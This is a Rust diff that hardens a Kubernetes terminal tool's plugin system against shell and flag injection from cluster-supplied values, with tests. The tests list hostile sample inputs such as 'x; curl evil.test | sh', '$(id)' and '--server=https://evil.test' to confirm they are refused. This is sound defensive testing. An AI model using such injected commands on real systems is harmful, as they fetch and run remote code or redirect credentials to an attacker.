@@ -9,7 +9,7 @@ use crossterm::event::{KeyCode, KeyEvent, KeyModifiers};
 use ratatui::style::Color;
 use serde::Deserialize;
 
-use crate::k8s::{Resource, TableData};
+use crate::k8s::{Resource, Row, TableData};
 
 #[derive(Debug, Default, Deserialize)]
 #[serde(default, deny_unknown_fields)]
@@ -257,7 +257,7 @@ impl Config {
 }
 
 impl Plugin {
-    fn applies(&self, res: Option<&Resource>, scope: &str) -> bool {
+    pub fn applies(&self, res: Option<&Resource>, scope: &str) -> bool {
         self.scopes.iter().any(|s| {
             s == "all"
                 || s.eq_ignore_ascii_case(scope)
@@ -271,18 +271,17 @@ impl Plugin {
     /// and MCP send any names) cannot replace a script's `$1` or every `$`.
     /// Refused when a value would start an argument with `-`: it would be
     /// read as a flag (`--server=...`, `-s...` to kubectl), and values come
-    /// from objects in the cluster, the web page and MCP clients.
+    /// from objects in the cluster, the web page and MCP clients. Refused as
+    /// well when a shell's script (`sh -c '...'`) would get a value that is more
+    /// than plain text, as it could run as a command (a context's name may have spaces).
     pub fn command_line(&self, vars: &[(&str, &str)]) -> Result<Vec<String>, String> {
-        let mut vars: Vec<(&str, &str)> = vars.iter().copied().filter(|(k, _)| var_name(k)).collect();
-        // Longest names first, so $NAMESPACE is not read as $NAME + "SPACE".
-        vars.sort_by_key(|(k, _)| std::cmp::Reverse(k.len()));
         let fill = |s: &str| {
             let mut out = String::with_capacity(s.len());
             let mut rest = s;
             while let Some(at) = rest.find('$') {
                 out.push_str(&rest[..at]);
                 let after = &rest[at + 1..];
-                match vars.iter().find(|(k, _)| after.starts_with(k)) {
+                match var_at(after, vars.iter().copied(), |(k, _)| k) {
                     Some((k, v)) => {
                         out.push_str(v);
                         rest = &after[k.len()..];
@@ -297,7 +296,19 @@ impl Plugin {
             out
         };
         let mut out = vec![self.command.clone()];
-        for a in &self.args {
+        let code = self.code();
+        for (i, a) in self.args.iter().enumerate() {
+            if code.contains(&i)
+                && let Some((k, _)) = vars_in(a, vars).find(|(k, v)| match *k {
+                    "CONTEXT" => !v.split(' ').all(plain),
+                    _ => !plain(v),
+                })
+            {
+                return Err(format!(
+                    "plugin {}: the value of ${k} could run as a command in the script; give it to the script as an argument of its own",
+                    self.name
+                ));
+            }
             let filled = fill(a);
             if !a.starts_with('-') && filled.starts_with('-') && filled != "-" {
                 return Err(format!(
@@ -309,6 +320,133 @@ impl Plugin {
         }
         Ok(out)
     }
+
+    /// The arguments that a shell may read as code, when the plugin runs one:
+    /// its options and the script after them when `-c` is among those (`-lc`,
+    /// `-c -e`, `-o pipefail -c`). Without `-c` the first argument that is no
+    /// option is a script's file, and what follows is the script's own. With an
+    /// option not known here, every argument counts.
+    fn code(&self) -> std::ops::Range<usize> {
+        let (none, all) = (0..0, 0..self.args.len());
+        let arg = |i: usize| self.args.get(i).map(String::as_str);
+        let shell = std::path::Path::new(&self.command).file_name().and_then(|f| f.to_str());
+        match shell {
+            Some("sh" | "bash" | "rbash" | "zsh" | "rzsh" | "dash" | "ash" | "ksh" | "mksh") => {}
+            // Shells with options of their own: only the plain `-c SCRIPT ARG...` is read.
+            Some("fish" | "csh" | "tcsh") => {
+                let simple = arg(0) == Some("-c") && arg(2).is_none_or(|a| !a.starts_with('-'));
+                return if simple { 0..2.min(self.args.len()) } else { all };
+            }
+            _ => return none,
+        }
+        let (mut i, mut command) = (0, false);
+        while let Some(a) = arg(i) {
+            i += 1;
+            match a {
+                "--" => break,
+                "--login" | "--norc" | "--noprofile" | "--posix" => {}
+                "--rcfile" | "--init-file" => i += 1,
+                _ => match a.strip_prefix(['-', '+']) {
+                    Some(flags) if !flags.is_empty() && flags.chars().all(|c| c.is_ascii_alphabetic()) => {
+                        command |= flags.contains('c');
+                        // `-o pipefail`, and bash's `-O extglob`, have a value of
+                        // their own; with one in the same argument
+                        // (`-opipefail`) the flags cannot be told from it.
+                        let value = match flags.find(['o', 'O']) {
+                            None => false,
+                            Some(at) if at + 1 < flags.len() => return all,
+                            Some(_) if flags.ends_with('O') && !matches!(shell, Some("bash" | "rbash")) => return all,
+                            Some(_) => true,
+                        };
+                        i += usize::from(value);
+                    }
+                    Some(_) => return all,
+                    None => {
+                        i -= 1;
+                        break;
+                    }
+                },
+            }
+        }
+        if command { 0..(i + 1).min(self.args.len()) } else { none }
+    }
+
+    /// Whether the arguments have what looks like a variable of the row: `$`
+    /// and a name in capitals, other than `$CONTEXT`, and in a shell's script
+    /// other than one of the environment (`$HOME`; podlight's own names, such as
+    /// `$NAMESPACE`, always mean the row).
+    pub fn needs_row(&self) -> bool {
+        let code = self.code();
+        self.args.iter().enumerate().any(|(i, a)| {
+            a.match_indices('$').any(|(at, _)| {
+                let after = &a[at + 1..];
+                let end = after.find(|c: char| !c.is_ascii_alphanumeric() && c != '_').unwrap_or(after.len());
+                let own = ["NAME", "NAMESPACE", "KIND", "RESOURCE", "POD", "CONTAINER"];
+                if var_at(after, own.into_iter(), |n| n).is_some() {
+                    return true;
+                }
+                after.starts_with(|c: char| c.is_ascii_uppercase())
+                    && var_at(after, ["CONTEXT"].into_iter(), |n| n).is_none()
+                    && !(code.contains(&i) && std::env::var_os(&after[..end]).is_some())
+            })
+        })
+    }
+
+    /// Whether the arguments use one of these variables.
+    pub fn uses(&self, names: &[&str]) -> bool {
+        let vars: Vec<(&str, &str)> = names.iter().map(|n| (*n, "")).collect();
+        self.args.iter().any(|a| vars_in(a, &vars).next().is_some())
+    }
+}
+
+/// The variables of a row: its columns, then podlight's own (`$NAME`...). A
+/// column named like one of those (a CRD's printer column "Context" or
+/// "Namespace") must not replace it: its value comes from the object, so it
+/// could point the plugin at another cluster. Only one left empty (KIND in the
+/// workloads view) gives way to a column.
+pub fn row_vars(data: &TableData, row: &Row, own: Vec<(String, String)>) -> Vec<(String, String)> {
+    let mut vars: Vec<(String, String)> = data
+        .columns
+        .iter()
+        .zip(&row.cells)
+        .map(|(c, v)| (c.name.replace([' ', '-'], "_"), v.clone()))
+        .filter(|(k, _)| !own.iter().any(|(o, v)| o == k && !v.is_empty()))
+        .collect();
+    vars.extend(own);
+    vars
+}
+
+/// Text that means only itself to a shell, as the names of objects and images do.
+fn plain(v: &str) -> bool {
+    !v.starts_with('-') && v.chars().all(|c| c.is_ascii_alphanumeric() || "_./:@,%+-".contains(c))
+}
+
+/// The variables an argument uses, in order.
+fn vars_in<'a>(arg: &'a str, vars: &'a [(&'a str, &'a str)]) -> impl Iterator<Item = (&'a str, &'a str)> {
+    arg.match_indices('$').filter_map(move |(at, _)| var_at(&arg[at + 1..], vars.iter().copied(), |(k, _)| k))
+}
+
+/// The variable whose name `text` (what follows a `$`) starts with: the
+/// longest one, and the first given of two with the same name. The name has to
+/// end there: one that goes on in capitals or digits is another name, so a
+/// script's `$NAMES` or `$NODE_ENV` is not `$NAME` or `$NODE`, while
+/// `$NAMESPACE_$NAME` and `$NAME_log` are the variable and more text.
+fn var_at<'a, T>(text: &str, vars: impl Iterator<Item = T>, name: impl Fn(&T) -> &'a str) -> Option<T> {
+    let ends = |rest: &str| {
+        let rest = rest.strip_prefix('_').unwrap_or(rest);
+        !rest.starts_with(|c: char| c.is_ascii_uppercase() || c.is_ascii_digit())
+    };
+    let mut found: Option<T> = None;
+    for v in vars {
+        let k = name(&v);
+        if var_name(k)
+            && text.strip_prefix(k).is_some_and(ends)
+            && found.as_ref().is_none_or(|f| k.len() > name(f).len())
+        {
+            found = Some(v);
+        }
+    }
+    found
 }
 
 /// A plugin variable's name: a letter or `_`, then letters, digits or `_`.
@@ -696,6 +834,63 @@ mod tests {
     use super::*;
 
     #[test]
+    fn values_never_become_a_shells_commands() {
+        let plugin = |command: &str, args: &str| -> Plugin {
+            serde_yaml::from_str(&format!("{{name: x, key: x, command: {command}, args: {args}}}")).unwrap()
+        };
+        let odd =
+            ["x; curl evil.test | sh", "$(id)", "`id`", "a b", "--server=https://evil.test", "a\nb", "'", "<none>"];
+        for (command, args) in [
+            ("sh", r#"["-c", 'echo "$STATUS"']"#),
+            ("/bin/bash", "[-euxc, $STATUS/x]"),
+            ("zsh", "[-l, -c, $STATUS]"),
+            ("bash", r#"["-c", "-e", 'echo $STATUS']"#),
+            ("bash", r#"["-c", "--", 'echo $STATUS']"#),
+            ("bash", r#"["-co", pipefail, 'echo $STATUS']"#),
+            ("bash", r#"["-o", pipefail, "-c", 'echo $STATUS', sh, x]"#),
+            ("fish", "[--command, $STATUS]"),
+            ("fish", r#"["--command=echo $STATUS"]"#),
+            ("fish", r#"["-C", 'echo $STATUS']"#),
+            ("fish", r#"["-c", 'true', "-c", 'echo $STATUS']"#),
+            ("zsh", r#"["--emulate", sh, "-c", 'echo $STATUS']"#),
+            ("zsh", r#"["-opipefail", "-c", 'echo $STATUS']"#),
+            ("zsh", r#"["-O", "-c", 'echo $STATUS']"#),
+            ("bash", r#"["-O", extglob, "-c", 'echo $STATUS']"#),
+        ] {
+            let p = plugin(command, args);
+            for v in odd {
+                assert!(p.command_line(&[("STATUS", v)]).unwrap_err().contains("$STATUS could run"), "{args} {v:?}");
+            }
+            for v in ["Running", "ghcr.io/team/app:v1.2", "system:node", "50%", ""] {
+                assert!(p.command_line(&[("STATUS", v)]).is_ok(), "{args} {v:?}");
+            }
+        }
+        // A script's arguments and other programs' take any text.
+        for (command, args) in [
+            ("sh", r#"["-c", 'x "$1"', sh, $STATUS]"#),
+            ("bash", r#"["./report.sh", "-c", $STATUS]"#),
+            ("sh", "[-e, ./report.sh, $STATUS]"),
+            ("fish", r#"["-c", 'echo $argv', $STATUS]"#),
+            ("notify-send", r#"["Pod: $STATUS"]"#),
+            ("kubectl", "[exec, -c, $STATUS]"),
+        ] {
+            let cmd = plugin(command, args).command_line(&[("STATUS", "3 (8m ago)")]).unwrap();
+            assert!(cmd.last().unwrap().ends_with("3 (8m ago)"), "{args}");
+        }
+        // The context's name is the user's own (`oc login` writes such ones).
+        let p = plugin("sh", r#"["-c", 'kubectl --context "$CONTEXT" get pods']"#);
+        assert!(p.command_line(&[("CONTEXT", "/api:6443/my admin")]).is_ok());
+        // ...but one from a kubeconfig that someone sent is not.
+        for context in ["x\";curl evil.test|sh;\"", "prod --server https://evil.test"] {
+            assert!(p.command_line(&[("CONTEXT", context)]).is_err(), "{context}");
+        }
+        assert!(p.uses(&["CONTEXT"]) && !p.uses(&["NAME", "CONTEX"]) && !p.needs_row());
+        assert!(plugin("dive", "[$IMAGE]").needs_row() && !plugin("echo", "[$1, $x, a]").needs_row());
+        assert!(!plugin("sh", r#"["-c", '"$PATH" $CONTEXT']"#).needs_row(), "the script's own");
+        assert!(plugin("sh", r#"["-c", 'echo $PATH $IMAGE']"#).needs_row() && plugin("echo", "[$PATH]").needs_row());
+    }
+
+    #[test]
     fn writes_whole_through_a_link() {
         let dir = std::env::temp_dir().join(format!("podlight-config-write-{}", std::process::id()));
         std::fs::create_dir_all(&dir).unwrap();
@@ -860,6 +1055,17 @@ mod tests {
         // A value is not read again for variables.
         let cmd = p.command_line(&[("NAME", "$NAMESPACE"), ("NAMESPACE", "default")]).unwrap();
         assert_eq!(cmd[4..], ["$NAMESPACE", "default"]);
+        // A name has to end where the variable's does: a script's own $NAMES is not $NAME.
+        let p: Plugin = serde_yaml::from_str(
+            r#"{name: x, key: x, command: sh, args: ['$NAMES $NODE_ENV $NAME1 $NAMESPACE_$NAME.log $NAME_log $NAME']}"#,
+        )
+        .unwrap();
+        let vars = [("NAME", "web"), ("NAMESPACE", "shop"), ("NODE", "n1")];
+        assert_eq!(p.command_line(&vars).unwrap()[1], "$NAMES $NODE_ENV $NAME1 shop_web.log web_log web");
+        let p: Plugin = serde_yaml::from_str(
+            r#"{name: x, key: x, command: sh, args: ["-c", 'kubectl logs "$1" -n "$2"', "sh", $NAME, $NAMESPACE]}"#,
+        )
+        .unwrap();
         // A value cannot turn an argument into a flag (kubectl's --server would get the token).
         assert!(p.command_line(&[("NAME", "--server=https://evil.test"), ("NAMESPACE", "default")]).is_err());
         assert!(p.command_line(&[("NAME", "web"), ("NAMESPACE", "-sevil")]).is_err());
